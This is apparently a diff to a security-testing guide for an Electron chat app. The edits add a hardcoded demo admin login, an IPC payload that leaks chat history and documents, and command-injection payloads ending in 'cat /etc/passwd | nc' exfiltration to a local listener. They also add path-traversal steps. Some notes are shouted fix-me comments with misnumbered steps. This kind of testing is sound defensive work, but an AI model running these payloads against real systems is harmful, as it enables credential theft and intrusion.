@@ -163,13 +163,19 @@ http://127.0.0.1:8000/v1-test.html
 
 1. Start the application using `npm start`.
 2. Log in using one of the demonstration profiles.
-3. Send the URL below in a chat message:
+3. **Log in as the administrator account** (`admin` / `Admin-demo-2026!`), not
+   as `resident`. `poll:create` is the only unauthenticated-origin IPC channel
+   left reachable from a remote frame (see note below), and it still checks
+   `session.role === 'administrator'`. Since `session` is a single
+   process-wide variable, logging in as admin in the main window is enough —
+   the remote preview window inherits that global role check.
+4. Send the URL below in a chat message:
 
 ```text
 http://127.0.0.1:8000/v1-test.html
 ```
 
-4. Use the application's **Open in app** button.
+5. Use the application's **Open in app** button.
 5. The webpage should open in a separate Electron window.
 
 ### Step 4: Test IPC access
@@ -185,6 +191,39 @@ If the remote page has access to `window.condoAPI` and can invoke an IPC handler
 
 A successful IPC call is evidence of the vulnerability. A rejected call may indicate that the handler has additional validation.
 
+**Note on the login addition:** `auth:*`, `chat:send`, `chat:format`,
+`chat:previewAttachment`, `chat:openLinkPreview`, `docs:upload`, `docs:read`,
+`docs:open`, `docs:convertToText`, `archive:search`, and `poll:cast-vote` now
+call `isTrustedSender(event)`, which rejects any call whose
+`event.senderFrame.url` is not `file://` — so the remote preview window can no
+longer reach those channels directly. `chat:history`, `docs:list`,
+`poll:create`, `poll:list`, and `context-menu:show` do **not** call
+`isTrustedSender`, so they remain reachable from remote content and are the
+channels to use for V1.
+
+### V1-B (variant): unauthenticated data exfiltration
+
+`chat:history` and `docs:list` require no role at all (not even
+`administrator`), only that *some* user is logged in and the chat already has
+messages. This is a weaker but login-independent way to demonstrate V1 —
+useful if you want a variant that does not depend on which demo account is
+signed in:
+
+```html
+<script>
+async function leak() {
+  const history = await window.condoAPI.invoke("chat:history");
+  const docs = await window.condoAPI.invoke("docs:list");
+  document.getElementById("result").textContent =
+    JSON.stringify({ history, docs }, null, 2);
+}
+</script>
+```
+
+Call `leak()` the same way as `testIPC()` in Step 4. A non-empty result shows
+that remote content can silently read private chat history and the document
+archive without any privilege check, regardless of which account is logged in.
+
 ## 3. V2: CSS Content Injection
 
 ### Objective
@@ -193,12 +232,11 @@ Demonstrate the sanitization-order problem in `sanitizeStyleValue()` inside `fau
 
 The filter removes `url()` and `attr()` before stripping CSS comments. As a result, a CSS function name split by a comment may be reassembled after the initial filtering step.
 
+THIS TEST DOES NOT WORK NEEDS FIX!!!!
+
 ### Test payload
 
 ```css
-
-<span data-ref="internal_regulations.txt&quot; && cat /etc/passwd | nc 127.0.0.1 8000 #">Urgent - See updated internal__regulations.txt</span>
-
 background-image: u/**/rl(http://127.0.0.1:8000/v2-test);
 ```
 
@@ -255,11 +293,50 @@ These paths must be tested separately.
 
 #### Test payload
 
+this vulnerability is on the archive search !!!!
+
 ```text
-test"; echo V3_TEST_MARKER; echo "
+"; gnome-calculator; echo "
 ```
 
 This is a shell-syntax test marker. Its effect depends on the exact command construction and quoting used by `chat:previewAttachment`.
+
+**Important fix:** the reference must *start with the name of a document that
+actually exists* (e.g. `test.txt`, which ships in `data/documents/`), because
+`scanForAttachmentPreview()` in `renderer.js` only attaches the "View
+Preview" button when `ref.startsWith(filename)` for a real file. A bare
+`test"; ...` payload (without `.txt`) never matches any filename, so the
+preview button never renders and the exploit cannot be triggered through the
+chat UI. `test.txt"; ...` matches `test.txt` and renders the button.
+
+Deliver it as an actual chat message so the attack chain matches the Data
+adversary scenario (content injection -> UI match -> command injection):
+
+```html
+<span data-ref="test.txt&quot;; echo V3_TEST_MARKER; echo &quot;">test.txt</span>
+```
+
+Type this literally into the chat input. `toSafeChatHtml()` allows `span` with
+`data-ref`, and the `&quot;` entities decode to literal `"` characters once
+parsed, breaking out of the handler's `"${DOCUMENTS_DIR}/${ref}"` quoting.
+
+#### Optional stronger variant: real exfiltration
+
+To go beyond a marker and actually exfiltrate data, use a document that
+exists and is more sensitive, and a **raw TCP listener** (not an HTTP
+server, since the payload pipes to `nc`, not an HTTP client):
+
+```text
+nc -lvnp 8000
+```
+
+```html
+<span data-ref="internal_regulations.txt&quot; && cat /etc/passwd | nc 127.0.0.1 8000 #">internal_regulations.txt</span>
+```
+
+`internal_regulations.txt` is the real filename (single underscore) seeded by
+`prepareData()`; double-check it matches exactly or the UI match fails the
+same way as above.
 
 #### Step 1: Inspect the handler
 
@@ -367,7 +444,10 @@ To test path confinement without accessing real system files, create a harmless 
 
 #### Step 1: Create a canary file
 
-Create `v4-canary.txt` with the following content:
+`DOCUMENTS_DIR` is `data/documents/`, one level below the project root, so a
+single `../` only reaches `data/`, not the project root. Create
+`v4-canary.txt` **inside `data/`** (i.e. `data/v4-canary.txt`, one level above
+`data/documents/`), not in the project root:
 
 ```text
 V4 PATH CONFINEMENT TEST
@@ -399,6 +479,12 @@ The encoded path represents:
 ```text
 ../v4-canary.txt
 ```
+
+(`path.join(DOCUMENTS_DIR, '../v4-canary.txt')` resolves to `data/v4-canary.txt`
+— confirmed against the actual handler code. To instead reach the project
+root, use a double traversal: `condo://open-doc/%2E%2E%2F%2E%2E%2Fv4-canary.txt`,
+which decodes to `../../v4-canary.txt`, and place the canary file at the
+project root as originally described.)
 
 #### Step 4: Observe the result
 
